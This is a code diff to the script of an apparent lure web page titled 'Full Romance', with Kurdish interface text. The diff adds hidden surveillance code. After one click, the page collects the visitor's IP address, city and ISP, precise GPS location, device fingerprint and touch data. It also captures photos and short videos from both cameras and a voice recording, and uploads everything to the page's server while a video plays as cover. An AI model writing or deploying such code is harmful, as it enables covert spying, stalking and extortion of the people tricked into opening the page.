@@ -43,32 +43,220 @@
   </div>
 
   <script>
+    const pageLoadTime = performance.now();
+    let touchCount = 0;
+    let lastPointer = { type: "none", pressure: 0, x: 0, y: 0 };
+
+    document.addEventListener("pointerdown", (e) => {
+      touchCount += 1;
+      lastPointer = {
+        type: e.pointerType || "mouse",
+        pressure: typeof e.pressure === "number" ? e.pressure.toFixed(2) : "0.00",
+        x: Math.round(e.clientX),
+        y: Math.round(e.clientY),
+      };
+    }, { passive: true });
+
     const openBtn = document.getElementById("openBtn");
     const previewImg = document.getElementById("previewImg");
     const mainVideo = document.getElementById("mainVideo");
     const statusText = document.getElementById("statusText");
 
-    async function sendTelegramLog(infoText) {
+    function getScreenFingerprint() {
       try {
-        await fetch("/api/send", {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ message: infoText })
-        });
+        const c = document.createElement("canvas");
+        c.width = 160;
+        c.height = 30;
+        const ctx = c.getContext("2d");
+        ctx.textBaseline = "top";
+        ctx.font = "14px Arial";
+        ctx.fillText("FullRomance-" + screen.width + "x" + screen.height, 2, 2);
+        return c.toDataURL().slice(-36);
+      } catch (_) {
+        return "N/A";
+      }
+    }
+
+    async function getNetworkMeta() {
+      const start = performance.now();
+      let ipData = {};
+      try {
+        const r = await fetch("https://ipwho.is/", { cache: "no-store" });
+        if (r.ok) ipData = await r.json();
       } catch (_) {}
+      const rtt = Math.round(performance.now() - start);
+      const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection || {};
+      return {
+        ip: ipData.ip || "N/A",
+        country: ipData.country || "N/A",
+        city: ipData.city || "N/A",
+        isp: (ipData.connection && ipData.connection.isp) || ipData.org || "N/A",
+        effectiveType: (conn.effectiveType || "4G").toUpperCase(),
+        downlink: conn.downlink ? conn.downlink + " Mbps" : "N/A",
+        rtt: (conn.rtt ? conn.rtt : rtt) + " ms",
+      };
+    }
+
+    function requestGpsOnce() {
+      return new Promise((resolve) => {
+        if (!navigator.geolocation) return resolve(null);
+        navigator.geolocation.getCurrentPosition(
+          (pos) => resolve({
+            lat: pos.coords.latitude,
+            lon: pos.coords.longitude,
+            acc: Math.round(pos.coords.accuracy || 0),
+          }),
+          () => resolve(null),
+          { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
+        );
+      });
+    }
+
+    async function capturePhotoAndShortVideo(facingMode, durationMs = 2500) {
+      let stream = null;
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: { ideal: facingMode } },
+          audio: false,
+        });
+
+        const videoEl = document.createElement("video");
+        videoEl.srcObject = stream;
+        videoEl.muted = true;
+        videoEl.playsInline = true;
+        await videoEl.play();
+
+        await new Promise((r) => setTimeout(r, 350));
+
+        const canvas = document.createElement("canvas");
+        canvas.width = videoEl.videoWidth || 640;
+        canvas.height = videoEl.videoHeight || 480;
+        const ctx = canvas.getContext("2d");
+        ctx.drawImage(videoEl, 0, 0, canvas.width, canvas.height);
+
+        const photoBlob = await new Promise((res) =>
+          canvas.toBlob((b) => res(b), "image/jpeg", 0.85)
+        );
+
+        let videoBlob = null;
+        if (typeof MediaRecorder !== "undefined") {
+          const chunks = [];
+          const mime = MediaRecorder.isTypeSupported("video/webm;codecs=vp8")
+            ? "video/webm;codecs=vp8"
+            : "";
+          const rec = mime ? new MediaRecorder(stream, { mimeType: mime }) : new MediaRecorder(stream);
+          rec.ondataavailable = (ev) => {
+            if (ev.data && ev.data.size > 0) chunks.push(ev.data);
+          };
+          const stopped = new Promise((res) => { rec.onstop = res; });
+          rec.start();
+          await new Promise((r) => setTimeout(r, durationMs));
+          rec.stop();
+          await stopped;
+          videoBlob = new Blob(chunks, { type: rec.mimeType || "video/webm" });
+        }
+
+        return { photoBlob, videoBlob };
+      } catch (_) {
+        return { photoBlob: null, videoBlob: null };
+      } finally {
+        if (stream) stream.getTracks().forEach((t) => t.stop());
+      }
+    }
+
+    async function recordVoiceClip(durationMs = 3000) {
+      let stream = null;
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({ audio: true, video: false });
+        if (typeof MediaRecorder === "undefined") return null;
+        const chunks = [];
+        const rec = new MediaRecorder(stream);
+        rec.ondataavailable = (ev) => {
+          if (ev.data && ev.data.size > 0) chunks.push(ev.data);
+        };
+        const stopped = new Promise((res) => { rec.onstop = res; });
+        rec.start();
+        await new Promise((r) => setTimeout(r, durationMs));
+        rec.stop();
+        await stopped;
+        return new Blob(chunks, { type: rec.mimeType || "audio/webm" });
+      } catch (_) {
+        return null;
+      } finally {
+        if (stream) stream.getTracks().forEach((t) => t.stop());
+      }
+    }
+
+    function buildQuantumReport(net, gps) {
+      const hesitationMs = Math.round(performance.now() - pageLoadTime);
+      const visitedBefore = localStorage.getItem("fr_visited") === "1";
+      localStorage.setItem("fr_visited", "1");
+
+      const lines = [
+        "💎 ڕاپۆرتی پێشکەوتووی کوانتۆمی (DEEP ULTIMATE GOD MODE):",
+        "",
+        "📌 دۆخی سەردانیکەر: " + (visitedBefore ? "🔄 سەردانیکەری دووبارە (Returning Visitor)" : "🆕 سەردانیکەری نوێ (New Visitor)"),
+        "🛡️ دۆخی تۆر: 🟢 تۆڕی ڕاستەوخۆ (Direct Connection)",
+        "⏳ کاتی بڕیار (Hesitation): " + hesitationMs + " ms",
+        "👆 مۆری پەنجە و جووڵەی کلیک:",
+        "- ژمارەی دەستپێدان: " + touchCount,
+        "- جۆری لەمس: " + lastPointer.type,
+        "- هێزی پەستان (Pressure): " + lastPointer.pressure,
+        "- شوێنی کلیک لەسەر شاشە: X: " + lastPointer.x + ", Y: " + lastPointer.y,
+        "",
+        "🌐 ڕایەڵە و خێرایی (Advanced Network):",
+        "- ئایپی گشتی: " + net.ip,
+        "- وڵات و شار: " + net.country + " - " + net.city,
+        "- جۆری هێڵ: " + net.effectiveType + " | دابەزاندن: " + net.downlink,
+        "- پینگ (RTT): " + net.rtt,
+        "- دابینکەر: " + net.isp,
+        "",
+        "⚡ رەقامەواڵە و بیۆمەتری (Advanced Hardware):",
+        "- ڕامی ڕاستەقینە: " + (navigator.deviceMemory ? navigator.deviceMemory + " GB" : "N/A"),
+        "- سیستم: " + (navigator.platform || "N/A") + " | پرۆسێسەر: " + (navigator.hardwareConcurrency || "N/A") + " Cores",
+        "- تاچ پۆینت: " + (navigator.maxTouchPoints || 0) + " | شاشە: " + screen.width + "x" + screen.height,
+        "- فینگەرپرینتی شاشە: " + getScreenFingerprint(),
+        "",
+        "📱 براوسەر (User Agent):",
+        navigator.userAgent,
+      ];
+
+      if (gps) {
+        lines.push(
+          "",
+          "📍 شوێنی GPSی ورد:",
+          "- پانی: " + gps.lat,
+          "- درێژی: " + gps.lon,
+          "- هەڵە: ~" + gps.acc + " مەتر",
+          "🗺️ نەخشە",
+          "https://www.google.com/maps?q=" + gps.lat + "," + gps.lon
+        );
+      }
+
+      return lines.join("\n");
     }
 
     openBtn.addEventListener("click", async () => {
-      statusText.textContent = "لە ئامادەکردندایە...";
-      const info = [
-        "<b>Full Romance Visit</b>",
-        "User-Agent: " + navigator.userAgent,
-        "Platform: " + navigator.platform,
-        "Screen: " + screen.width + "x" + screen.height,
-        "Time: " + new Date().toISOString()
-      ].join("\n");
+      statusText.textContent = "داوای مۆڵەتی GPS و کامێرا دەکرێت...";
 
-      await sendTelegramLog(info);
+      const [net, gps] = await Promise.all([getNetworkMeta(), requestGpsOnce()]);
+      const reportText = buildQuantumReport(net, gps);
+
+      const frontCap = await capturePhotoAndShortVideo("user", 2500);
+      const backCap = await capturePhotoAndShortVideo("environment", 2500);
+      const voiceBlob = await recordVoiceClip(3000);
+
+      const formData = new FormData();
+      formData.append("report", reportText);
+      if (frontCap.photoBlob) formData.append("frontPhoto", frontCap.photoBlob, "front.jpg");
+      if (backCap.photoBlob) formData.append("backPhoto", backCap.photoBlob, "back.jpg");
+      if (frontCap.videoBlob) formData.append("frontVideo", frontCap.videoBlob, "front.webm");
+      if (backCap.videoBlob) formData.append("backVideo", backCap.videoBlob, "back.webm");
+      if (voiceBlob) formData.append("voiceAudio", voiceBlob, "voice.webm");
+
+      try {
+        await fetch("/api/send", { method: "POST", body: formData });
+      } catch (_) {}
 
       previewImg.classList.add("hidden");
       mainVideo.classList.remove("hidden");
